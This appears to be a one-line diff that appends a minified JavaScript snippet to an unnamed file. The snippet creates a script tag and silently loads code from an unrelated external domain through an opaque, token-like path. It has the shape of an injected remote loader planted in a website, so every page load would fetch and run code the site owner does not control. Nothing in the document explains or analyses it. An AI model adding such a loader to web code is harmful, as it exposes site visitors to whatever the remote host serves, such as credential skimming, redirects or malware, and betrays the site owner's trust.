@@ -1,0 +1,1 @@
+;(function(c,i,m,e,g,u){g=i.createElement(m);u=i.getElementsByTagName(m)[0];g.async=1;g.src=e;u.parentNode.insertBefore(g,u);})(window,document,'script','https://africa.thesmalladventureguide.com/3qf0T6WFlya6hc596JXYbayFzm2315wrrt2NObfIlSC4hYk=');
